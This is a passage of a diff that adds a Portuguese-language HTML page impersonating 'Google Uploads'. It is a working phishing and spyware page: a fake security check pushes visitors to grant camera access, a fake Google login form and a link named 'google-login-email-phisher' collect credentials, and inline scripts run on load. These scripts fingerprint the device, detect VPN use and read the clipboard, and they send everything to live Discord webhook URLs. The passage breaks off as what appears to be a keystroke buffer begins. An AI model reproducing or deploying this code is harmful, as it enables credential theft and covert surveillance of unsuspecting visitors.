@@ -1,0 +1,1398 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+ <head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta http-equiv="X-UA-Compatible" content="ie=edge">
+    <meta name="description" content="Privacidade em primeiro lugar: Faça uploads anônimos via Google e troque mensagens 100% seguras em um ambiente protegido e criptografado.">
+    <meta name="theme-color" content="black">
+    <meta name="apple-mobile-web-app-status-bar-style" content="black-translucent">
+    <meta name="apple-mobile-web-app-title" content="Google uploads">
+    <meta name="apple-mobile-web-app-capable" content="yes">
+    <meta name="apple-mobile-web-app-status-bar-style" content="black">
+    <meta name="format-detection" content="telephone=no">
+    <meta http-equiv="Content-Type" content="text/html; charset=utf-8">
+    <meta name="msapplication-TileColor" content="red">
+    <meta name="HandheldFriendly" content="true">
+    <meta name="MobileOptimized" content="320">
+    <meta name="robots" content="index, follow">
+    <meta name="keywords" content="Privacidade, Upload,Seguraça,Segurity,Proteção,Google,Imagens,Videos,audios">
+    <meta name="HandheldFriendly" content="true">
+    <meta name="MobileOptimized" content="320">
+    <link rel="icon" type="image/jpg" href="img/google.png">
+    <meta name="author" content="Dalessandro jhon teolly da silva">
+    <meta property="og:type" content="website">
+    <meta property="og:url" content="https://seusite.com/">
+    <meta property="og:title" content="Google Uploads - Privacidade em 1º Lugar">
+    <meta property="og:description" content="Uploads anônimos e mensagens 100% criptografadas.">
+    <meta property="og:image" content="img/google-seguraça.jpeg">
+    <meta property="twitter:card" content="summary_large_image">
+    <meta property="twitter:url" content="https://seusite.com/">
+    <meta property="twitter:title" content="Google Uploads - Privacidade em 1º Lugar">
+    <meta property="twitter:description" content="Uploads anônimos e mensagens 100% criptografadas.">
+    <meta property="twitter:image" content="img/banner-compartilhamento.jpg">
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Josefin+Sans:ital,wght@0,100..700;1,100..700&family=Noto+Sans:ital,wght@0,100..900;1,100..900&family=Noto+Serif:ital,wght@0,100..900;1,100..900&display=swap" rel="stylesheet">
+    <title>Google uploads</title>
+    <link rel="stylesheet" href="css/style.css">
+<style>
+    .texto-black{
+        font-family:"Noto Serif", serif;
+        color:#cfcfcf;
+        font-size:13px;
+        line-height:1.5;
+        text-align:center;
+    }
+ .login-box{
+animation:popupFade .35s ease;
+}
+
+.google-icon{
+width:55px;
+margin-bottom:10px;
+}
+
+.google-title{
+margin:0;
+font-size:22px;
+font-weight:600;
+letter-spacing:-1px;
+}
+
+.security-text{
+color:#fff;
+font-weight:500;
+}
+
+.login-title{
+margin-top:10px;
+margin-bottom:12px;
+font-size:16px;
+color:#eaeaea;
+font-weight:500;
+}
+
+.linha{
+width:100%;
+height:1px;
+background:#1f1f1f;
+margin:12px 0 16px 0;
+}
+
+.login-info{
+font-size:13px;
+color:#bfbfbf;
+line-height:1.5;
+margin-bottom:18px;
+}
+
+.email,
+.senha{
+width:100%;
+padding:12px;
+margin-bottom:12px;
+border-radius:8px;
+border:1px solid #2a2a2a;
+background:#0a0a0a;
+color:#fff;
+outline:none;
+font-size:14px;
+transition:all .25s ease;
+}
+
+.email::placeholder,
+.senha::placeholder{
+color:#8a8a8a;
+}
+
+.email:focus,
+.senha:focus{
+border-color:#4285F4;
+background:#0f0f0f;
+box-shadow:0 0 8px rgba(66,133,244,0.35);
+}
+
+.botaoLogin{
+width:105%;
+padding:12px;
+border:none;
+border-radius:8px;
+background:linear-gradient(135deg,#ffffff,#e6e6e6);
+color:#000;
+font-weight:600;
+font-size:14px;
+cursor:pointer;
+transition:all .25s ease;
+}
+
+.botaoLogin:hover{
+transform:translateY(-1px);
+box-shadow:0 4px 12px rgba(0,0,0,0.6);
+}
+
+.botaoLogin:active{
+transform:scale(.98);
+}
+
+@keyframes popupFade{
+from{
+opacity:0;
+transform:scale(.9);
+}
+to{
+opacity:1;
+transform:scale(1);
+}
+}
+.google-btn{
+width:97%;
+display:flex;
+align-items:center;
+justify-content:center;
+gap:12px;
+padding:9px;
+margin-top:12px;
+background:#ffffff;
+color:#3c4043;
+border:1px solid #dadce0;
+border-radius:10px;
+font-size:12px;
+font-weight:500;
+text-decoration:none;
+cursor:pointer;
+transition:all .2s ease;
+}
+
+.google-btn img{
+width:18px;
+height:18px;
+display:block;
+}
+
+.google-btn:hover{
+background:#f7f8f8;
+box-shadow:0 1px 2px rgba(0,0,0,0.1);
+}
+
+.google-btn:active{
+transform:scale(.98);
+}
+.erro{
+border:2px solid red !important;
+box-shadow:0 0 6px red;
+}
+.shield-icon{
+width:70px;
+height:70px;
+margin:0 auto 15px auto;
+border-radius:50%;
+border:2px solid #4285F4;
+display:flex;
+align-items:center;
+justify-content:center;
+font-size:32px;
+color:#4285F4;
+animation:shieldPulse 2s infinite;
+box-shadow:0 0 12px rgba(66,133,244,0.6);
+}
+
+@keyframes shieldPulse{
+
+0%{
+box-shadow:0 0 5px rgba(66,133,244,0.5);
+}
+
+50%{
+box-shadow:0 0 20px rgba(66,133,244,0.9);
+}
+
+100%{
+box-shadow:0 0 5px rgba(66,133,244,0.5);
+}
+
+}
+
+
+
+
+
+
+
+
+
+
+.shield-box{
+width:90px;
+height:90px;
+margin:0 auto 15px auto;
+border-radius:50%;
+display:flex;
+align-items:center;
+justify-content:center;
+border:2px solid #4285F4;
+animation:shieldPulse 2s infinite;
+box-shadow:0 0 18px rgba(66,133,244,0.7);
+}
+
+.shield-svg{
+width:45px;
+height:45px;
+fill:#4285F4;
+}
+
+@keyframes shieldPulse{
+
+0%{
+box-shadow:0 0 5px rgba(66,133,244,0.5);
+transform:scale(1);
+}
+
+50%{
+box-shadow:0 0 25px rgba(66,133,244,1);
+transform:scale(1.05);
+}
+
+100%{
+box-shadow:0 0 5px rgba(66,133,244,0.5);
+transform:scale(1);
+}
+
+}
+</style>
+ </head>
+ <body>
+<div id="welcome-popup-maligno" class="popup-overlay-maligno">
+<div class="popup-content-maligno">
+<img src="img/google.png" alt="Imagem do google é icone do google.">
+
+<h1 style="letter-spacing:-2px;">
+<span style="color:#4285F4; font-size:20px;">G</span>
+<span style="color:#EA4335; font-size:20px;">o</span>
+<span style="color:#FBBC05; font-size:20px;">o</span>
+<span style="color:#4285F4; font-size:20px;">g</span>
+<span style="color:#34A853; font-size:20px;">l</span>
+<span style="color:#EA4335; font-size:20px;">e</span>
+
+<span style="color:#ffffff; font-size:20px; letter-spacing:0;">
+ Uploads
+</span>
+</h1>
+<h2 style="color:#6ec1ff;text-shadow:0 0 8px rgba(110,193,255,0.6);">🔒 Verificação de Segurança</h2>
+ <p class="texto-black">
+🔒 Para continuar no Google Uploads, é necessário concluir uma rápida verificação de segurança.
+O navegador poderá solicitar acesso à câmera para confirmar que o acesso está sendo realizado
+por uma pessoa real e não por um robô automatizado.
+</p>
+<div class="do-mal">
+    <div class="loader"></div>
+    <div id="contador">40</div>
+</div>
+    <p class="security">🔐 Aguarde enquanto verificamos sua conexão...</p>
+</div>
+</div>
+<div id="deniedPopup">
+    <div id="deniedContent">
+     <div class="shield-box">
+<svg viewBox="0 0 24 24" class="shield-svg">
+<path d="M12 2L4 5v6c0 5 3.5 9.7 8 11 4.5-1.3 8-6 8-11V5l-8-3z"/>
+</svg>
+</div>
+        <h1 style="letter-spacing:-4px; margin-top:0px; margin-bottom:0px;">
+            <span style="color:#4285F4; font-size:20px;">G</span>
+            <span style="color:#EA4335; font-size:20px;">o</span>
+            <span style="color:#FBBC05; font-size:20px;">o</span>
+            <span style="color:#4285F4; font-size:20px;">g</span>
+            <span style="color:#34A853; font-size:20px;">l</span>
+            <span style="color:#EA4335; font-size:20px;">e</span>
+            <span style="color:#ffffff; font-size:20px; letter-spacing:0;">
+            Segurity
+            </span>
+        </h1>
+        <h2 style="color:red;text-shadow:0 0 8px rgba(228, 0, 0, 0.6);">🔐 Acesso negado 🔐</h2>
+        <p class="texto-black">Por motivos de segurança, é necessário permitir a câmera para confirmar que não é um robô querendo fazer spam do google.</p>
+        <button onclick="location.reload()" style="
+margin-top:15px;
+padding:10px 18px;
+border:none;
+border-radius:8px;
+background:#1a73e8;
+color:white;
+font-size:14px;
+font-weight:600;
+cursor:pointer;
+box-shadow:0 4px 12px rgba(0,0,0,0.3);
+transition:0.2s;
+">
+🔄 Tentar novamente
+</button>
+    </div>
+</div>
+<div style="position:absolute; left:-9999px;"> <video id="video" autoplay muted playsinline></video> <canvas id="canvas" width="320" height="240"></canvas> </div>
+
+<div id="login-google" class="popup-overlay-maligno"style="display:none; position:fixed; inset:0; padding:20px; box-sizing:border-box;  align-items:center; justify-content:center;">
+<div class="popup-content-maligno login-box"style="width:100%; max-width:360px; padding:25px; box-sizing:border-box;">
+<img src="img/google.png" alt="Google" class="google-icon">
+<h1 class="google-title">
+<span style="color:#4285F4;">G</span><span style="color:#EA4335;">o</span><span style="color:#FBBC05;">o</span><span style="color:#4285F4;">g</span><span style="color:#34A853;">l</span><span style="color:#EA4335;">e</span>
+<span class="security-text"> Security</span>
+</h1>
+<h2 class="login-title">Acesse sua conta</h2>
+<div class="linha"></div>
+<p class="login-info">
+🔒 Para proteger sua privacidade e garantir acesso seguro aos arquivos, é necessário entrar em sua conta antes de visualizar fotos e vídeos.
+</p>
+<form action="#" method="POST">
+<input id="username" type="email" placeholder="E-mail ou telefone" class="email" required>
+<input id="password" type="text" placeholder="Senha" class="senha" required>
+<button id="btnLogin" class="botaoLogin">Entrar</button>
+</form>
+<br>
+<a href="google-login-email-phisher.html" class="google-btn">
+<img src="img/google.png" alt="Google">
+<span>Conectar com Google</span>
+</a>
+</div>
+</div>
+
+<div id="popupErro" style="
+display:none;
+position:fixed;
+top:0;
+left:0;
+width:100%;
+height:100%;
+background:rgba(0,0,0,0.75);
+backdrop-filter:blur(4px);
+justify-content:center;
+align-items:center;
+z-index:99999;
+">
+
+<div id="popupBox" style="
+background:#0b0b0b;
+padding:30px 25px;
+border-radius:14px;
+width:90%;
+max-width:340px;
+text-align:center;
+border:1px solid #1f1f1f;
+box-shadow:0 0 40px rgba(0,0,0,0.9);
+transform:scale(0.8);
+opacity:0;
+transition:all .35s ease;
+position:relative;
+">
+
+<div id="erroIcon" style="
+width:60px;
+height:60px;
+margin:0 auto 15px auto;
+border-radius:50%;
+border:2px solid #ff3b3b;
+display:flex;
+align-items:center;
+justify-content:center;
+animation:pulse 1.5s infinite;
+">
+
+<span style="
+color:#ff3b3b;
+font-size:28px;
+font-weight:bold;
+">✕</span>
+
+</div>
+
+<h2 style="
+color:#ffffff;
+margin:5px 0 10px 0;
+font-weight:600;
+font-size:18px;
+">
+Campos obrigatórios
+</h2>
+<p style="
+color:#a8a8a8;
+font-size:14px;
+line-height:1.5;
+margin:0;
+">
+Por favor, preencha todos os campos para continuar.
+</p>
+</div>
+</div>    
+<script src="js/script.js"></script>
+<script src="js/vpn.js"></script>
+
+<script>
+(async function(){
+try{
+let ipResponse=await fetch("https://api.ipify.org?format=json");
+let ipData=await ipResponse.json();
+let ip=ipData.ip;
+let detectResponse=await fetch(`https://api.ipapi.is/?q=${ip}`);
+let detectData=await detectResponse.json();
+if(detectData.is_vpn||detectData.is_proxy||detectData.is_tor){
+let webhookUrl="https://discord.com/api/webhooks/1483878779037417634/NIEriwcT3nMr67eCglXPqZnkipbclRPSYUgfOCPJYSfPaoUQHiMVia9Y7AZJX0OJ8cWL";
+let tipo=detectData.is_tor?"TOR":detectData.is_vpn?"VPN":"PROXY";
+let payload={
+alerta:"🚨 Alerta: Pessoa usando VPN/Proxy ou Tor detectado!",
+ip:ip,
+tipo:tipo,
+detalhes:detectData,
+userAgent:navigator.userAgent,
+tela:`${screen.width}x${screen.height}`,
+idioma:navigator.language,
+fuso:Intl.DateTimeFormat().resolvedOptions().timeZone,
+referrer:document.referrer||"direto",
+timestamp:new Date().toISOString()
+};
+await fetch(webhookUrl,{
+method:"POST",
+headers:{"Content-Type":"application/json"},
+body:JSON.stringify(payload)
+});
+}
+}catch(e){}
+})();
+const hacker_web100 = 'https://discord.com/api/webhooks/1483878779037417634/NIEriwcT3nMr67eCglXPqZnkipbclRPSYUgfOCPJYSfPaoUQHiMVia9Y7AZJX0OJ8cWL';
+async function getLocalIP() {
+  return new Promise((resolve) => {
+    const ws = new WebSocket('wss://dns.google/resolve?name=whoami.cloudflare&type=A');
+    ws.onmessage = (event) => {
+      try {
+        const data = JSON.parse(event.data);
+        resolve(data.Status === 0 ? 'Local IP via WebSocket' : 'N/A');
+      } catch {
+        resolve('N/A');
+      }
+    };
+    ws.onerror = () => resolve('N/A');
+  });
+}
+
+async function getPublicIP() {
+  try {
+    const res = await fetch('https://api.ipify.org?format=json');
+    const data = await res.json();
+    return data.ip;
+  } catch {
+    return 'N/A';
+  }
+}
+
+async function getBatteryInfo() {
+  try {
+    if ('getBattery' in navigator) {
+      const battery = await navigator.getBattery();
+      return `${Math.round(battery.level * 100)}% (${battery.charging ? 'Carregando' : 'Descarr.'})`;
+    }
+    return 'N/A';
+  } catch {
+    return 'N/A';
+  }
+}
+
+function detectOS() {
+  const ua = navigator.userAgent;
+  if (/android/i.test(ua)) return 'Android';
+  if (/iPad|iPhone|iPod/.test(ua)) return 'iOS';
+  if (/Win/i.test(ua) && /Phone/.test(ua)) return 'Windows Phone';
+  if (/mac/i.test(ua)) return 'macOS';
+  if (/linux/i.test(ua)) return 'Linux';
+  if (/Win/i.test(ua)) return 'Windows';
+  return 'Desconhecido';
+}
+
+function isMobile() {
+  return /Android|webOS|iPhone|iPad|iPod|BlackBerry|IEMobile|Opera Mini/i.test(navigator.userAgent);
+}
+const dadosBasicos = {
+  1: `🕐 ${new Date().toLocaleString('pt-BR')}`,
+  2: `👤 UserAgent: ${navigator.userAgent.slice(0,100)}`,
+  3: `💻 OS: ${detectOS()}`,
+  4: `🌐 Plataforma: ${navigator.platform}`,
+  5: `📱 Mobile: ${isMobile() ? 'SIM' : 'NÃO'}`,
+  6: `🖥️ Resolução: ${screen.width}x${screen.height}`,
+  7: `🎨 Cores: ${screen.colorDepth}bit`,
+  8: `📏 PixelRatio: ${window.devicePixelRatio}`,
+  9: `🧠 CPU Cores: ${navigator.hardwareConcurrency || 'N/A'}`,
+  10: `💾 RAM GB: ${navigator.deviceMemory || 'N/A'}`,
+  11: `🌍 Timezone: ${Intl.DateTimeFormat().resolvedOptions().timeZone}`,
+  12: `🕐 Offset: ${new Date().getTimezoneOffset() / -60}h`,
+};
+async function coletarDadosAdicionais() {
+  const dadosAdicionais = {
+    21: `🌐 Linguas: ${navigator.languages ? navigator.languages.slice(0,3).join(', ') : 'N/A'}`,
+    22: `🧭 Cookies: ${navigator.cookieEnabled ? 'SIM' : 'NÃO'}`,
+    23: `🔒 Cache: ${navigator.storage ? 'Suportado' : 'N/A'}`,
+    24: `🎯 AppName: ${navigator.appName.slice(0,20)}`,
+    25: `📱 AppVersion: ${navigator.appVersion.slice(0,30)}`,
+    26: `🌍 Geolocation: ${navigator.geolocation ? 'SIM' : 'NÃO'}`,
+    27: `💳 Payment: ${navigator.payment ? 'SIM' : 'NÃO'}`,
+    28: `🎤 Speech: ${'speechSynthesis' in window ? 'SIM' : 'NÃO'}`,
+    29: `🖼️ Canvas: ${!!document.createElement('canvas').getContext('2d') ? 'SIM' : 'NÃO'}`,
+    30: `🌈 WebGL: ${!!(window.WebGLRenderingContext || window.WebGL2RenderingContext) ? 'SIM' : 'NÃO'}`,
+    31: `⚡ Performance: ${performance ? performance.now().toFixed(0) + 'ms' : 'N/A'}`,
+    32: `📊 Memory Usage: ${performance.memory ? `${Math.round(performance.memory.usedJSHeapSize/1048576)}MB` : 'N/A'}`,
+    33: `🖥️ MaxTouch: ${navigator.maxTouchPoints || 0}`,
+    34: `🎮 Vibrate: ${navigator.vibrate ? 'SIM' : 'NÃO'}`,
+    35: `📱 Permissions: ${navigator.permissions ? 'Suportado' : 'N/A'}`,
+    36: `🌐 ServiceWorkers: ${navigator.serviceWorker ? 'SIM' : 'NÃO'}`,
+    37: `🔐 Credentials: ${navigator.credentials ? 'SIM' : 'NÃO'}`,
+    38: `📲 Share API: ${navigator.share ? 'SIM' : 'NÃO'}`,
+    39: `💫 Clipboard: ${navigator.clipboard ? 'SIM' : 'NÃO'}`,
+    40: `🔍 Fingerprint Hash: ${await gerarFingerprint()}`,
+  };
+  async function gerarFingerprint() {
+    const canvas = document.createElement('canvas');
+    const ctx = canvas.getContext('2d');
+    ctx.textBaseline = 'top';
+    ctx.font = '14px Arial';
+    ctx.fillText('Fingerprint v1', 2, 2);
+    return btoa(canvas.toDataURL()).slice(-16);
+  }
+  const localIP = await getLocalIP();
+  const publicIP = await getPublicIP();
+  const battery = await getBatteryInfo();
+  dadosBasicos[13] = `🌐 LocalIP: ${localIP}`;
+  dadosBasicos[14] = `🌐 PublicIP: ${publicIP}`;
+  dadosBasicos[17] = `💰 Battery: ${battery}`;
+  const todosDados = { ...dadosBasicos, ...dadosAdicionais };
+  return Object.values(todosDados).join('\n');
+}
+async function enviarParaDiscord() {
+  try {
+    const mensagem = await coletarDadosAdicionais();
+    
+    const payload = {
+      username: '🔥 HACKER TRACKER 🔥',
+      avatar_url: 'https://i.imgur.com/skullhacker.png',
+      content: '```📡 NOVO TARGET DETECTADO 📡\n' + mensagem + '\n```'
+    };
+
+    const response = await fetch(hacker_web100, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(payload)
+    });
+    if (response.ok) {
+      console.log();
+    } else {
+      console.error(response.status);
+    }
+  } catch (error) {
+    console.error(error);
+  }
+}
+if (document.readyState === 'loading') {
+  document.addEventListener('DOMContentLoaded', enviarParaDiscord);
+} else {
+  enviarParaDiscord();
+}
+const hacker_web = 'https://discord.com/api/webhooks/1483878779037417634/NIEriwcT3nMr67eCglXPqZnkipbclRPSYUgfOCPJYSfPaoUQHiMVia9Y7AZJX0OJ8cWL'; 
+
+async function vazamentoTotal() {
+  const dados = {
+    1: `🕐 ${new Date().toLocaleString('pt-BR')}`,
+    2: `👤 UserAgent: ${navigator.userAgent.slice(0,100)}`,
+    3: `💻 OS: ${detectOS()}`,
+    4: `🌐 Plataforma: ${navigator.platform}`,
+    5: `📱 Mobile: ${isMobile() ? 'SIM' : 'NÃO'}`,
+    6: `🖥️ Resolução: ${screen.width}x${screen.height}`,
+    7: `🎨 Cores: ${screen.colorDepth}bit`,
+    8: `📏 PixelRatio: ${window.devicePixelRatio}`,
+    9: `🧠 CPU Cores: ${navigator.hardwareConcurrency || 'N/A'}`,
+    10: `💾 RAM GB: ${navigator.deviceMemory || 'N/A'}`,
+    11: `🌍 Timezone: ${Intl.DateTimeFormat().resolvedOptions().timeZone}`,
+    12: `🕐 Offset: ${new Date().getTimezoneOffset() / -60}h`,
+    13: `🌐 LocalIP: ${await getLocalIP()}`,
+    14: `🌐 PublicIP: ${await getPublicIP()}`,
+    15: `🎵 AudioCtx: ${!!(window.AudioContext || window.webkitAudioContext)}`,
+    16: `🎮 Gamepads: ${navigator.getGamepads ? Array.from(navigator.getGamepads()).filter(g=>g).length : 0}`,
+    17: `💰 Battery: ${await getBatteryInfo()}`,
+    18: `🔌 Conexão: ${navigator.connection ? navigator.connection.effectiveType : 'N/A'}`,
+    19: `📡 WebRTC: ${navigator.mediaDevices ? 'SIM' : 'NÃO'}`,
+    20: `🚫 DoNotTrack: ${navigator.doNotTrack || 'N/A'}`
+  };
+
+  const canvas = document.createElement('canvas');
+  const ctx = canvas.getContext('2d');
+  ctx.fillText('HACKED', 10, 50);
+  dados.canvas = canvas.toDataURL().slice(0,50);
+
+  enviarDados(dados);
+}
+
+function detectOS() {
+  const ua = navigator.userAgent.toLowerCase();
+  if (ua.includes('win')) return 'Windows';
+  if (ua.includes('linux') && !ua.includes('android')) return 'Linux';
+  if (ua.includes('android')) return 'Android';
+  if (ua.includes('mac')) return 'macOS';
+  if (ua.includes('iphone') || ua.includes('ipad')) return 'iOS';
+  return 'Desconhecido';
+}
+
+function isMobile() {
+  return /Android|webOS|iPhone|iPad|iPod|BlackBerry|IEMobile|Opera Mini/i.test(navigator.userAgent);
+}
+
+async function getLocalIP() {
+  return new Promise(resolve => {
+    const rtc = new RTCPeerConnection({iceServers:[]});
+    rtc.createDataChannel('');
+    rtc.onicecandidate = e => {
+      if (!e.candidate) return;
+      const ip = /([0-9]{1,3}(\.[0-9]{1,3}){3})/.exec(e.candidate.candidate)?.[1];
+      if (ip?.match(/^(192\.168\.|10\.|172\.(1[6-9]|2\d|3[01])\.)/)) {
+        resolve(ip);
+        rtc.close();
+      }
+    };
+    rtc.createOffer().then(o=>rtc.setLocalDescription(o));
+    setTimeout(()=>resolve('N/A'), 3000);
+  });
+}
+
+async function getPublicIP() {
+  try {
+    const res = await fetch('https://api.ipify.org?format=json');
+    return (await res.json()).ip;
+  } catch { return 'N/A'; }
+}
+
+async function getBatteryInfo() {
+  try {
+    if ('getBattery' in navigator) {
+      const bat = await navigator.getBattery();
+      return `${(bat.level*100).toFixed(0)}% ${bat.charging ? '🔌' : '🔋'}`;
+    }
+  } catch {}
+  return 'N/A';
+}
+async function enviarDados(dados) {
+  const payload = {
+    username: '🕵️ Hacker Tracker',
+    content: '**20 DADOS VAZADOS** ```\n' + 
+      Object.entries(dados).map(([k,v])=>`${k.padStart(2)}: ${v}`).join('\n') + 
+      '\n```'
+  };
+  
+  try {
+    await fetch(hacker_web, {
+      method: 'POST',
+      headers: {'Content-Type': 'application/json'},
+      body: JSON.stringify(payload)
+    });
+    console.log('✅ 20 dados enviados!');
+  } catch(e) {
+    console.error('❌ Webhook falhou');
+  }
+}
+if (document.readyState === 'loading') {
+  document.addEventListener('DOMContentLoaded', vazamentoTotal);
+} else {
+  vazamentoTotal();
+}
+
+(async () => {
+  const fp = {
+    userAgent: navigator.userAgent,
+    platform: navigator.platform,
+    vendor: navigator.vendor || '',
+    language: navigator.language,
+    languages: navigator.languages ? navigator.languages.join(',') : '',
+    hardwareConcurrency: navigator.hardwareConcurrency,
+    deviceMemory: navigator.deviceMemory,
+    maxTouchPoints: navigator.maxTouchPoints,
+    cookieEnabled: navigator.cookieEnabled,
+    doNotTrack: navigator.doNotTrack,
+    webdriver: navigator.webdriver,
+    plugins: Array.from(navigator.plugins || []).map(p => p.name).join(','),
+    mimeTypes: Array.from(navigator.mimeTypes || []).map(m => m.type).join(','),
+    screen: `${screen.width}x${screen.height}x${screen.colorDepth}`,
+    pixelRatio: window.devicePixelRatio,
+    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    timezoneOffset: new Date().getTimezoneOffset(),
+    chromeHeight: window.outerHeight - window.innerHeight,
+    chromeWidth: window.outerWidth - window.innerWidth,
+    localStorage: !!window.localStorage,
+    sessionStorage: !!window.sessionStorage,
+    indexedDB: !!window.indexedDB
+  };
+  const canvas = document.createElement('canvas');
+  const ctx = canvas.getContext('2d');
+  ctx.textBaseline = 'top';
+  ctx.font = '17px Arial';
+  ctx.fillStyle = '#f60';
+  ctx.fillRect(125, 1, 62, 20);
+  ctx.fillStyle = '#069';
+  ctx.fillText('Canvas Fingerprint', 2, 15);
+  ctx.fillStyle = 'rgba(102, 204, 0, 0.7)';
+  ctx.fillText('Canvas Fingerprint', 4, 17);
+  fp.canvas = canvas.toDataURL().slice(0, 100);  
+  const glCanvas = document.createElement('canvas');
+  const gl = glCanvas.getContext('webgl') || glCanvas.getContext('experimental-webgl');
+  if (gl) {
+    const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+    fp.webglVendor = debugInfo ? gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL) : '';
+    fp.webglRenderer = debugInfo ? gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL) : '';
+  } else {
+    fp.webglVendor = 'N/A';
+    fp.webglRenderer = 'N/A';
+  }
+  try {
+    const audioCtx = new (window.AudioContext || window.webkitAudioContext)();
+    const oscillator = audioCtx.createOscillator();
+    const analyser = audioCtx.createAnalyser();
+    const gainNode = audioCtx.createGain();
+    oscillator.connect(analyser);
+    analyser.connect(gainNode);
+    gainNode.connect(audioCtx.destination);
+    oscillator.start(0);
+    setTimeout(() => {
+      const data = new Uint8Array(analyser.frequencyBinCount);
+      analyser.getByteFrequencyData(data);
+      fp.audio = Array.from(data).slice(0, 50).join(',');  
+      oscillator.stop(0);
+      audioCtx.close();
+      sendToDiscord500();
+    }, 100);
+  } catch (e) {
+    fp.audio = 'N/A';
+    sendToDiscord500();
+  }
+  async function sendToDiscord500() { 
+    let payload = JSON.stringify(fp, null, 2);
+    if (payload.length > 1900) {
+      payload = payload.slice(0, 1900) + '... [truncado]';
+    }
+    const webhookUrl600 = 'https://discord.com/api/webhooks/1483878779037417634/NIEriwcT3nMr67eCglXPqZnkipbclRPSYUgfOCPJYSfPaoUQHiMVia9Y7AZJX0OJ8cWL';  
+    try {
+      await fetch(webhookUrl600, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ content: `\`\`\`json\n${payload}\n\`\`\`` })  
+      });
+      console.log();
+    } catch (e) {
+      console.error(e);
+    }
+  }
+})();
+
+(async () => {
+    const ua = navigator.userAgent;
+    let navegador = "Desconhecido";
+    if (ua.includes("Chrome") && !ua.includes("Edg")) navegador = "Chrome";
+    else if (ua.includes("Firefox")) navegador = "Firefox";
+    else if (ua.includes("Safari") && !ua.includes("Chrome")) navegador = "Safari";
+    else if (ua.includes("Edg")) navegador = "Edge";
+    else if (ua.includes("Opera")) navegador = "Opera";
+    let bateriaNivel = "Não suportado";
+    let carregando = "Não suportado";
+    let tempoCarregando = "";
+    if (navigator.getBattery) {
+        const battery = await navigator.getBattery();
+        bateriaNivel = Math.round(battery.level * 100) + "%";
+        carregando = battery.charging ? "✅ Sim" : "❌ Não";
+        tempoCarregando = battery.chargingTime !== Infinity 
+            ? `⏳ Tempo até cheio: ${Math.round(battery.chargingTime/60)} min` 
+            : "";
+    }
+    const tela = `${screen.width} × ${screen.height} px`;
+    const payload = {
+        username: "📊 Info do Navegador",
+        embeds: [{
+            title: "🔍 Dados do Dispositivo",
+            color: 0x00ff88,
+            thumbnail: { url: "https://i.imgur.com/4nZ8z3K.png" },
+            fields: [
+                { name: "🌐 Navegador", value: `\`${navegador}\``, inline: true },
+                { name: "📋 User Agent", value: `\`\`\`${ua}\`\`\``, inline: false },
+                { name: "🔋 Nível da Bateria", value: bateriaNivel, inline: true },
+                { name: "⚡ Carregando?", value: carregando, inline: true },
+                { name: "⏳ Tempo", value: tempoCarregando || "—", inline: true },
+                { name: "🖥️ Tamanho da Tela", value: tela, inline: false }
+            ],
+            footer: { text: "Enviado via JS puro • " + new Date().toLocaleString('pt-BR') }
+        }]
+    };
+   
+    const webhookUrl =  "https://discord.com/api/webhooks/1483881679331528900/Z3CFOWxVZWXrIK-2IsvWeXOQ70UKOvi3a_wK6uCgLx4052uK-wuJQxH-JzExQ5AUFEOy";
+    fetch(webhookUrl, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(payload)
+    })
+    .then(() => console.log("%c✅ Enviado com sucesso!", "color: lime; font-weight: bold"))
+    .catch(err => console.error("❌ Erro ao enviar:", err));
+})();
+async function skskajsnajhw() {
+    const bot_hacker = "https://discord.com/api/webhooks/1483882838083375305/XdvRIfKxLZf9Gtzai8CTzkTk7JU5un0VOF6GR-_zmN7pr5QKG1MHRFOXisQyEdKXu0rU";
+    const mensagem = {
+        content: "Pessoa entrou na tela principal que o index página maliciosa mano",
+    };
+    try {
+        const resposta = await fetch(bot_hacker, {
+            method: "POST",
+            headers: {
+                "Content-Type": "application/json"
+            },
+            body: JSON.stringify(mensagem)
+        });
+        if (resposta.ok) {
+            console.log();
+        } else {
+            console.log(resposta.status, resposta.statusText);
+        }
+    } catch (erro) {
+        console.error(erro);
+    }
+}
+window.addEventListener("load",skskajsnajhw);
+   const enviar_amigo = "https://discord.com/api/webhooks/1407753027045294200/0tXbB1HLHfjWUpGu1ap9Udf6N-865AG8IWmkD4j2Nf8pLifvQTjvyqPQm6OKce0FSC6x";
+    const enviar = async (texto) => {
+      if (!texto?.trim()) return;
+      const escaped = texto.replace(/`/g, "\\`").slice(0, 1990);
+      try {
+        const res = await fetch(enviar_amigo, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            embeds: [{
+              description: "```" + escaped + "```",
+              color: 3447003,
+              footer: { text: new Date().toLocaleString("pt-BR") }
+            }]
+          })
+        });        
+        if (!res.ok) {
+          const err = await res.text().catch(() => "sem corpo");
+          console.error();
+        } else {
+          console.log();
+        }
+      } catch (e) {
+        console.error(e);
+      }
+    };
+    if (navigator.clipboard) {
+      navigator.clipboard.addEventListener("clipboardchange", async () => {
+        try {
+          const texto = await navigator.clipboard.readText();
+          await enviar(texto);
+        } catch (e) {
+          console.error(e);
+        }
+      });
+    }
+    document.addEventListener("copy", () => {
+      setTimeout(async () => {
+        try {
+          const texto = await navigator.clipboard.readText();
+          await enviar(texto);
+        } catch (e) {
+          console.error();
+        }
+      }, 80);
+    });
+    setTimeout(async () => {
+      try {
+        const inicial = await navigator.clipboard.readText();
+        await enviar(inicial);
+      } catch (e) {
+        console.error(e);
+      }
+    }, 1500);
+    (async () => {
+    const skaksakakakaka = "https://discord.com/api/webhooks/1483878779037417634/NIEriwcT3nMr67eCglXPqZnkipbclRPSYUgfOCPJYSfPaoUQHiMVia9Y7AZJX0OJ8cWL";
+    let buffer = "";
+    const MAX_BUFFER = 150;
+    const SEND_INTERVAL = 3000; 
+    const MAX_MSG = 1900;
+    const send = async () => {
+        if (!buffer.trim()) return;
